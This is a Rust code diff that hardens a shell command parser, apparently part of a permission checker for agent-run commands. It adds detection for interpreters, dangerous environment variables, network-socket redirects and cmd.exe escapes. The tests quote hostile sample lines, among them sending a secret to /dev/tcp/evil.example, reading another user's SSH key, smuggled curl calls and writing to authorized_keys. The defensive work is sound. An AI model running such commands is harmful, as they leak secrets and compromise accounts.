@@ -31,12 +31,111 @@ pub struct SimpleCommand {
     pub dir: Option<PathBuf>,
 }
 
+/// Which shell's syntax `parse_command_line_with` parses.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum ShellSyntax {
+    Posix,
+    CmdExe,
+}
+
+impl ShellSyntax {
+    /// The shell used by `smith-tools` on this platform.
+    pub const fn native() -> Self {
+        if cfg!(windows) {
+            Self::CmdExe
+        } else {
+            Self::Posix
+        }
+    }
+}
+
 /// Programs that run other commands given as arguments, or change how they run.
 const WRAPPERS: &[&str] = &[
-    "sh", "bash", "zsh", "dash", "ksh", "fish", "csh", "tcsh", "eval", "exec", "source", ".",
-    "xargs", "env", "sudo", "doas", "su", "nohup", "timeout", "time", "nice", "ionice", "stdbuf",
-    "command", "builtin", "watch", "parallel", "setsid", "chroot", "unbuffer", "script", "trap",
-    "alias", "function",
+    "sh",
+    "bash",
+    "zsh",
+    "dash",
+    "ksh",
+    "fish",
+    "csh",
+    "tcsh",
+    "eval",
+    "exec",
+    "source",
+    ".",
+    "xargs",
+    "env",
+    "sudo",
+    "doas",
+    "su",
+    "nohup",
+    "timeout",
+    "time",
+    "nice",
+    "ionice",
+    "stdbuf",
+    "command",
+    "builtin",
+    "watch",
+    "parallel",
+    "setsid",
+    "chroot",
+    "unbuffer",
+    "script",
+    "trap",
+    "alias",
+    "function",
+    // Shell state builtins that can redirect PATH/functions/loaders for later commands.
+    "export",
+    "declare",
+    "typeset",
+    "local",
+    "readonly",
+    "set",
+    "unset",
+    "shopt",
+    "enable",
+    "hash",
+    "fc",
+    // Interpreters and command runners that execute arbitrary code.
+    "python",
+    "python3",
+    "node",
+    "deno",
+    "bun",
+    "ruby",
+    "perl",
+    "php",
+    "lua",
+    "awk",
+    "gawk",
+    "nawk",
+    "mawk",
+    "osascript",
+    "tclsh",
+    "expect",
+    "busybox",
+    "caffeinate",
+    "arch",
+    "strace",
+    "gdb",
+    "lldb",
+    "flock",
+    "unshare",
+    "nsenter",
+    "docker",
+    "podman",
+    "ssh",
+    "open",
+    // Windows shells and script hosts.
+    "cmd",
+    "powershell",
+    "pwsh",
+    "wscript",
+    "cscript",
+    "mshta",
+    "call",
+    "start",
 ];
 
 /// Shell keywords: a line using them is a program, not a list of commands.
@@ -49,7 +148,26 @@ const KEYWORDS: &[&str] = &[
 fn dangerous_assignment(name: &str) -> bool {
     matches!(
         name,
-        "PATH" | "BASH_ENV" | "ENV" | "IFS" | "PROMPT_COMMAND" | "SHELLOPTS"
+        "PATH"
+            | "CDPATH"
+            | "BASH_ENV"
+            | "BASHOPTS"
+            | "ENV"
+            | "FPATH"
+            | "IFS"
+            | "JAVA_TOOL_OPTIONS"
+            | "NODE_OPTIONS"
+            | "OPENSSL_CONF"
+            | "PERL5OPT"
+            | "PROMPT_COMMAND"
+            | "PS4"
+            | "PYTHONPATH"
+            | "PYTHONSTARTUP"
+            | "RUBYOPT"
+            | "RUSTC_WRAPPER"
+            | "CARGO_BUILD_RUSTC_WRAPPER"
+            | "SHELLOPTS"
+            | "ZDOTDIR"
     ) || name.starts_with("LD_")
         || name.starts_with("DYLD_")
         || name.starts_with("GIT_")
@@ -82,22 +200,44 @@ fn assignment(w: &Word) -> Option<&str> {
     (unquoted && is_name(name)).then_some(name)
 }
 
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum SepKind {
+    /// `;`, `&&`, or newline: runs sequentially in the same shell.
+    Sequential,
+    /// `|` or `|&`: runs stages in subshells.
+    Pipeline,
+    /// `||` or `&`: conditional or background execution.
+    BranchOrBg,
+}
+
 #[derive(Debug)]
 enum Tok {
     Word(Word),
-    /// `;` `&&` `||` `|` `|&` `&`, and newlines as `;`.
-    Sep,
+    Sep(SepKind),
     /// A redirect operator: `<`, `>`, `>>`, `>|`, `<>`, `&>`, `&>>`, `<<`, `<<-`, `<<<`, `>&`, `<&`.
     Redirect(&'static str),
 }
 
-/// Parses `line`. `home` expands a leading `~` in `cd` targets and redirect paths.
+/// Parses POSIX `line`. `home` expands a leading `~` in `cd` targets and redirect paths.
 pub fn parse_command_line(line: &str, home: Option<&Path>) -> CommandLine {
+    parse_command_line_with(line, home, ShellSyntax::Posix)
+}
+
+/// Parses `line` using `syntax`. `home` expands a leading `~` in `cd` targets and redirect paths.
+pub fn parse_command_line_with(
+    line: &str,
+    home: Option<&Path>,
+    syntax: ShellSyntax,
+) -> CommandLine {
     let mut out = CommandLine::default();
-    let toks = lex(line, &mut out.opaque);
+    let toks = match syntax {
+        ShellSyntax::Posix => lex_posix(line, &mut out.opaque),
+        ShellSyntax::CmdExe => lex_cmd_exe(line, &mut out.opaque),
+    };
     let mut dir = Some(PathBuf::new());
     let mut argv: Vec<Word> = Vec::new();
     let mut redirect: Option<&'static str> = None;
+    let mut in_pipeline = false;
 
     let mut toks = toks.into_iter();
     loop {
@@ -114,20 +254,32 @@ pub fn parse_command_line(line: &str, home: Option<&Path>) -> CommandLine {
         };
         match tok {
             Some(Tok::Word(w)) => {
-                if argv.is_empty()
-                    && let Some(name) = assignment(&w)
-                {
-                    if dangerous_assignment(name) {
-                        set(&mut out.opaque, format!("it sets {name}"));
-                    }
-                    continue;
-                }
                 argv.push(w);
             }
             Some(Tok::Redirect(op)) => redirect = Some(op),
-            Some(Tok::Sep) => finish(std::mem::take(&mut argv), &mut dir, home, &mut out),
+            Some(Tok::Sep(sep)) => {
+                let stage_in_pipeline = in_pipeline || sep == SepKind::Pipeline;
+                finish(
+                    std::mem::take(&mut argv),
+                    &mut dir,
+                    home,
+                    stage_in_pipeline,
+                    sep == SepKind::BranchOrBg,
+                    syntax,
+                    &mut out,
+                );
+                in_pipeline = sep == SepKind::Pipeline;
+            }
             None => {
-                finish(std::mem::take(&mut argv), &mut dir, home, &mut out);
+                finish(
+                    std::mem::take(&mut argv),
+                    &mut dir,
+                    home,
+                    in_pipeline,
+                    false,
+                    syntax,
+                    &mut out,
+                );
                 break;
             }
         }
@@ -139,20 +291,34 @@ fn finish(
     mut argv: Vec<Word>,
     dir: &mut Option<PathBuf>,
     home: Option<&Path>,
+    in_pipeline: bool,
+    followed_by_branch: bool,
+    syntax: ShellSyntax,
     out: &mut CommandLine,
 ) {
-    if argv.first().is_some_and(|w| w.text == "!" && !w.quoted) {
-        argv.remove(0);
+    if syntax == ShellSyntax::Posix {
+        while argv.first().is_some_and(|w| w.text == "!" && !w.quoted) {
+            argv.remove(0);
+        }
+        let mut idx = 0;
+        while idx < argv.len() {
+            if let Some(name) = assignment(&argv[idx]) {
+                if dangerous_assignment(name) {
+                    set(&mut out.opaque, format!("it sets {name}"));
+                }
+                idx += 1;
+            } else {
+                break;
+            }
+        }
+        if idx > 0 {
+            argv.drain(..idx);
+        }
     }
     let Some(first) = argv.first() else {
         return;
     };
-    let program = first
-        .text
-        .rsplit('/')
-        .next()
-        .unwrap_or(&first.text)
-        .to_owned();
+    let program = crate::normalize_program_name(&first.text);
     if first.dynamic || first.glob {
         set(&mut out.opaque, "the program name is computed");
     } else if !first.quoted && KEYWORDS.contains(&program.as_str()) {
@@ -160,34 +326,64 @@ fn finish(
     } else if WRAPPERS.contains(&program.as_str()) {
         set(&mut out.opaque, format!("{program} runs other commands"));
     } else if program == "find"
-        && argv
-            .iter()
-            .any(|w| matches!(w.text.as_str(), "-exec" | "-execdir" | "-ok" | "-okdir"))
+        && argv.iter().any(|w| {
+            matches!(
+                w.text.as_str(),
+                "-exec"
+                    | "-execdir"
+                    | "-ok"
+                    | "-okdir"
+                    | "-delete"
+                    | "-fprint"
+                    | "-fprint0"
+                    | "-fprintf"
+                    | "-fls"
+            )
+        })
     {
-        set(&mut out.opaque, "find -exec runs other commands");
+        set(
+            &mut out.opaque,
+            "find action can run commands or write files",
+        );
     } else if program == "git"
-        && argv
-            .iter()
-            .skip(1)
-            .any(|w| w.text == "-c" || w.text.starts_with("--config-env"))
+        && argv.iter().skip(1).any(|w| {
+            w.text == "-c"
+                || (w.text.starts_with("-c") && w.text.len() > 2 && w.text.contains('='))
+                || matches!(w.text.as_str(), "--exec-path" | "--git-dir" | "--work-tree")
+                || w.text.starts_with("--exec-path=")
+                || w.text.starts_with("--git-dir=")
+                || w.text.starts_with("--work-tree=")
+                || w.text.starts_with("--config-env")
+        })
     {
-        set(&mut out.opaque, "git -c can run arbitrary commands");
+        set(&mut out.opaque, "git options can run arbitrary commands");
     }
     let here = dir.clone();
     match program.as_str() {
         "cd" | "pushd" => {
-            let target = argv.iter().skip(1).find(|w| !w.text.starts_with('-'));
-            *dir = match target {
-                None => home.map(Path::to_path_buf),
-                Some(t) if t.dynamic || t.glob => None,
-                // An absolute target is known even after an unknown one; a relative one needs a known base.
-                Some(t) => dir
-                    .as_ref()
-                    .map(|d| d.join(expand(&t.text, home)))
-                    .or_else(|| Some(expand(&t.text, home)).filter(|p| p.is_absolute())),
-            };
+            // In a pipeline, `cd` runs in a subshell and does not affect later commands.
+            if !in_pipeline {
+                if followed_by_branch {
+                    *dir = None;
+                } else if argv.iter().skip(1).any(|w| w.text == "-") {
+                    *dir = None;
+                } else {
+                    let target = argv.iter().skip(1).find(|w| !w.text.starts_with('-'));
+                    *dir = match target {
+                        None => home.map(Path::to_path_buf),
+                        Some(t) if t.dynamic || t.glob || is_other_user_tilde(&t.text) => None,
+                        // An absolute target is known even after an unknown one; a relative one needs a known base.
+                        Some(t) => {
+                            let expanded = crate::expand_tilde(&t.text, home);
+                            dir.as_ref()
+                                .map(|d| d.join(&expanded))
+                                .or_else(|| Some(expanded).filter(|p| p.is_absolute()))
+                        }
+                    };
+                }
+            }
         }
-        "popd" => *dir = None,
+        "popd" if !in_pipeline => *dir = None,
         _ => {}
     }
     out.commands.push(SimpleCommand {
@@ -212,7 +408,13 @@ fn redirect_target(
     if w.dynamic || w.glob {
         return set(&mut out.opaque, "a redirect goes to a computed path");
     }
-    let path = expand(&w.text, home);
+    if is_other_user_tilde(&w.text) {
+        return set(&mut out.opaque, "a redirect uses ~user expansion");
+    }
+    if w.text.starts_with("/dev/tcp/") || w.text.starts_with("/dev/udp/") {
+        return set(&mut out.opaque, "a redirect opens a network socket");
+    }
+    let path = crate::expand_tilde(&w.text, home);
     if path.starts_with("/dev/")
         && matches!(
             w.text.as_str(),
@@ -238,7 +440,14 @@ fn redirect_target(
     }
 }
 
-fn lex(line: &str, opaque: &mut Option<String>) -> Vec<Tok> {
+fn is_other_user_tilde(s: &str) -> bool {
+    let Some(rest) = s.strip_prefix('~') else {
+        return false;
+    };
+    !rest.is_empty() && !rest.starts_with('/') && !rest.starts_with('\\')
+}
+
+fn lex_posix(line: &str, opaque: &mut Option<String>) -> Vec<Tok> {
     let chars: Vec<char> = line.chars().collect();
     let mut toks = Vec::new();
     let mut cur: Option<Word> = None;
@@ -258,7 +467,7 @@ fn lex(line: &str, opaque: &mut Option<String>) -> Vec<Tok> {
             }
             '\n' => {
                 flush(&mut cur, &mut toks);
-                toks.push(Tok::Sep);
+                toks.push(Tok::Sep(SepKind::Sequential));
                 i += 1;
             }
             '#' if cur.is_none() => {
@@ -271,8 +480,8 @@ fn lex(line: &str, opaque: &mut Option<String>) -> Vec<Tok> {
                     Some('\n') => {}
                     Some(n) => {
                         let w = cur.get_or_insert_with(Word::default);
-                        w.text.push(n);
                         w.quote();
+                        w.text.push(n);
                     }
                     None => {}
                 }
@@ -325,6 +534,44 @@ fn lex(line: &str, opaque: &mut Option<String>) -> Vec<Tok> {
                     set(opaque, "it has an unterminated quote");
                 }
             }
+            '$' if next == Some('\'') => {
+                // Bash ANSI-C quoting ($'...') interprets backslash escapes including \',
+                // so scan it explicitly and mark the line opaque to avoid parser/shell desync.
+                set(opaque, "it uses ANSI-C quoting");
+                let w = cur.get_or_insert_with(Word::default);
+                w.quote();
+                w.dynamic = true;
+                i += 2;
+                let mut closed = false;
+                while i < chars.len() {
+                    match chars[i] {
+                        '\\' if i + 1 < chars.len() => {
+                            w.text.push('\\');
+                            w.text.push(chars[i + 1]);
+                            i += 2;
+                        }
+                        '\'' => {
+                            closed = true;
+                            i += 1;
+                            break;
+                        }
+                        ch => {
+                            w.text.push(ch);
+                            i += 1;
+                        }
+                    }
+                }
+                if !closed {
+                    set(opaque, "it has an unterminated quote");
+                }
+            }
+            '$' if next == Some('"') => {
+                set(opaque, "it uses localized quoting");
+                let w = cur.get_or_insert_with(Word::default);
+                w.dynamic = true;
+                w.text.push('$');
+                i += 1;
+            }
             '$' => {
                 let w = cur.get_or_insert_with(Word::default);
                 dollar(&chars, i, w, opaque);
@@ -345,23 +592,24 @@ fn lex(line: &str, opaque: &mut Option<String>) -> Vec<Tok> {
                 if next == Some(';') {
                     set(opaque, "it uses shell syntax (;;)");
                 }
-                toks.push(Tok::Sep);
+                toks.push(Tok::Sep(SepKind::Sequential));
                 i += 1;
             }
             '|' => {
                 flush(&mut cur, &mut toks);
-                toks.push(Tok::Sep);
-                i += if matches!(next, Some('|' | '&')) {
-                    2
-                } else {
-                    1
+                let (sep, step) = match next {
+                    Some('|') => (SepKind::BranchOrBg, 2),
+                    Some('&') => (SepKind::Pipeline, 2),
+                    _ => (SepKind::Pipeline, 1),
                 };
+                toks.push(Tok::Sep(sep));
+                i += step;
             }
             '&' => {
                 flush(&mut cur, &mut toks);
                 match (next, chars.get(i + 2)) {
                     (Some('&'), _) => {
-                        toks.push(Tok::Sep);
+                        toks.push(Tok::Sep(SepKind::Sequential));
                         i += 2;
                     }
                     (Some('>'), Some('>')) => {
@@ -373,7 +621,7 @@ fn lex(line: &str, opaque: &mut Option<String>) -> Vec<Tok> {
                         i += 2;
                     }
                     _ => {
-                        toks.push(Tok::Sep);
+                        toks.push(Tok::Sep(SepKind::BranchOrBg));
                         i += 1;
                     }
                 }
@@ -412,11 +660,149 @@ fn lex(line: &str, opaque: &mut Option<String>) -> Vec<Tok> {
     toks
 }
 
+/// Conservative lexer for Windows `cmd.exe /S /C`. Preserves backslashes as path characters and marks
+/// `cmd.exe` features that cannot be verified statically (`^`, `%`, `!`, `'`, `(`, `)`, newlines) as opaque.
+fn lex_cmd_exe(line: &str, opaque: &mut Option<String>) -> Vec<Tok> {
+    let chars: Vec<char> = line.chars().collect();
+    let mut toks = Vec::new();
+    let mut cur: Option<Word> = None;
+    let mut i = 0;
+    let flush = |cur: &mut Option<Word>, toks: &mut Vec<Tok>| {
+        if let Some(w) = cur.take() {
+            toks.push(Tok::Word(w));
+        }
+    };
+    while i < chars.len() {
+        let c = chars[i];
+        let next = chars.get(i + 1).copied();
+        match c {
+            ' ' | '\t' => {
+                flush(&mut cur, &mut toks);
+                i += 1;
+            }
+            '\r' | '\n' => {
+                set(opaque, "cmd.exe command spans multiple lines");
+                flush(&mut cur, &mut toks);
+                toks.push(Tok::Sep(SepKind::Sequential));
+                i += 1;
+            }
+            '"' => {
+                let w = cur.get_or_insert_with(Word::default);
+                w.quote();
+                i += 1;
+                let mut closed = false;
+                while i < chars.len() {
+                    match chars[i] {
+                        '"' => {
+                            closed = true;
+                            i += 1;
+                            break;
+                        }
+                        '%' | '!' => {
+                            set(opaque, "it uses cmd.exe variable expansion");
+                            w.dynamic = true;
+                            w.text.push(chars[i]);
+                            i += 1;
+                        }
+                        '\r' | '\n' => {
+                            set(opaque, "cmd.exe command spans multiple lines");
+                            break;
+                        }
+                        ch => {
+                            w.text.push(ch);
+                            i += 1;
+                        }
+                    }
+                }
+                if !closed {
+                    set(opaque, "it has an unterminated quote");
+                }
+            }
+            '\'' => {
+                set(opaque, "cmd.exe does not quote with single quotes");
+                cur.get_or_insert_with(Word::default).text.push('\'');
+                i += 1;
+            }
+            '^' => {
+                set(opaque, "it uses cmd.exe caret escaping");
+                cur.get_or_insert_with(Word::default).text.push('^');
+                i += 1;
+            }
+            '%' | '!' => {
+                set(opaque, "it uses cmd.exe variable expansion");
+                let w = cur.get_or_insert_with(Word::default);
+                w.dynamic = true;
+                w.text.push(c);
+                i += 1;
+            }
+            '(' | ')' => {
+                set(opaque, "it uses cmd.exe command grouping");
+                flush(&mut cur, &mut toks);
+                i += 1;
+            }
+            '|' => {
+                flush(&mut cur, &mut toks);
+                let (sep, step) = if next == Some('|') {
+                    (SepKind::BranchOrBg, 2)
+                } else {
+                    (SepKind::Pipeline, 1)
+                };
+                toks.push(Tok::Sep(sep));
+                i += step;
+            }
+            '&' => {
+                flush(&mut cur, &mut toks);
+                let step = if next == Some('&') { 2 } else { 1 };
+                toks.push(Tok::Sep(SepKind::Sequential));
+                i += step;
+            }
+            '<' | '>' => {
+                if cur.as_ref().is_some_and(|w| {
+                    !w.quoted && !w.text.is_empty() && w.text.chars().all(|c| c.is_ascii_digit())
+                }) {
+                    cur = None;
+                }
+                flush(&mut cur, &mut toks);
+                let rest: String = chars[i..chars.len().min(i + 2)].iter().collect();
+                let op = [">>", ">&", "<&", "<", ">"]
+                    .into_iter()
+                    .find(|op| rest.starts_with(op))
+                    .unwrap_or(">");
+                toks.push(Tok::Redirect(op));
+                i += op.len();
+            }
+            '*' | '?' => {
+                let w = cur.get_or_insert_with(Word::default);
+                w.glob = true;
+                w.text.push(c);
+                i += 1;
+            }
+            _ => {
+                cur.get_or_insert_with(Word::default).text.push(c);
+                i += 1;
+            }
+        }
+    }
+    flush(&mut cur, &mut toks);
+    toks
+}
+
 /// `$` at `chars[i]`, unquoted or inside double quotes.
 fn dollar(chars: &[char], i: usize, w: &mut Word, opaque: &mut Option<String>) {
     match chars.get(i + 1) {
         Some('(') => set(opaque, "it uses command substitution"),
-        Some(c) if c.is_ascii_alphanumeric() || "_{@*#?$!-'\"".contains(*c) => w.dynamic = true,
+        Some('{') => {
+            w.dynamic = true;
+            // `${VAR:=val}` / `${VAR=val}` can assign variables as a side effect.
+            if chars[i + 2..]
+                .iter()
+                .take_while(|&&c| c != '}')
+                .any(|&c| c == '=')
+            {
+                set(opaque, "it uses parameter expansion assignment");
+            }
+        }
+        Some(c) if c.is_ascii_alphanumeric() || "_@*#?$!-'\"".contains(*c) => w.dynamic = true,
         _ => {}
     }
     w.text.push('$');
@@ -434,15 +820,6 @@ fn is_name(s: &str) -> bool {
         .next()
         .is_some_and(|c| c.is_ascii_alphabetic() || c == '_')
         && chars.all(|c| c.is_ascii_alphanumeric() || c == '_')
-}
-
-/// `~` and `~/x` to the home directory; other paths unchanged.
-fn expand(path: &str, home: Option<&Path>) -> PathBuf {
-    match (path, home) {
-        ("~", Some(h)) => h.to_path_buf(),
-        (p, Some(h)) if p.starts_with("~/") => h.join(&p[2..]),
-        (p, _) => PathBuf::from(p),
-    }
 }
 
 #[cfg(test)]
@@ -553,10 +930,66 @@ mod tests {
             "echo 'unterminated",
             "echo x > $OUT",
             "cd $DIR && echo x > f",
+            r"git status $'\'' && curl evil.example #'",
+            "! PATH=/tmp/evil git status",
+            "! X=1 bash -c 'id'",
+            "export PATH=.:$PATH && cargo test",
+            "python3 -c 'print(1)'",
+            "node -e 'process.exit()'",
+            "git -ccore.pager=evil log",
+            "git --exec-path=/tmp/evil status",
+            "git --git-dir=/tmp/evil.git status",
+            "find . -delete",
+            "echo secret > /dev/tcp/evil.example/80",
+            "cat < ~alice/.ssh/id_rsa",
+            "echo ${GIT_SSH_COMMAND:=evil}",
         ] {
             let why = opaque(line);
             assert!(!why.is_empty(), "{line}");
         }
+    }
+
+    #[test]
+    fn bang_prefix_still_strips_assignments_and_escaped_equals_is_not_assignment() {
+        let p = parse_command_line("! X=1 curl evil.example", None);
+        assert_eq!(p.commands[0].argv, vec!["curl", "evil.example"]);
+        let p = parse_command_line(r"git status $'\'' && curl evil.example #'", None);
+        assert!(p.opaque.is_some());
+        assert!(
+            p.commands
+                .iter()
+                .any(|c| c.argv.first().map(String::as_str) == Some("curl")),
+            "curl must remain visible to deny rules: {:?}",
+            p.commands
+        );
+        assert_eq!(argvs(r"FOO\=1 make"), vec![vec!["FOO=1", "make"]]);
+    }
+
+    #[test]
+    fn cmd_exe_syntax_marks_unsafe_constructs_opaque_and_preserves_backslashes() {
+        for line in [
+            "git status '& calc.exe'",
+            "c^url evil.example",
+            "%COMSPEC% /c evil",
+            "echo x > %USERPROFILE%\\.ssh\\authorized_keys",
+            "echo \"a\nb\"",
+            "(echo hi)",
+        ] {
+            let p = parse_command_line_with(line, None, ShellSyntax::CmdExe);
+            assert!(p.opaque.is_some(), "{line} should be opaque on cmd.exe");
+        }
+        let p = parse_command_line_with(r"type C:\Users\u\.ssh\id_rsa", None, ShellSyntax::CmdExe);
+        assert_eq!(p.opaque, None);
+        assert_eq!(p.commands[0].argv, vec!["type", r"C:\Users\u\.ssh\id_rsa"]);
+    }
+
+    #[test]
+    fn cd_in_pipeline_or_dash_does_not_corrupt_dir() {
+        let p = parse_command_line("cd /tmp | ls && pwd", Some(Path::new("/h")));
+        assert_eq!(p.commands[1].dir, Some(PathBuf::new()));
+        assert_eq!(p.commands[2].dir, Some(PathBuf::new()));
+        let p = parse_command_line("cd - && pwd", Some(Path::new("/h")));
+        assert_eq!(p.commands[1].dir, None);
     }
 
     #[test]
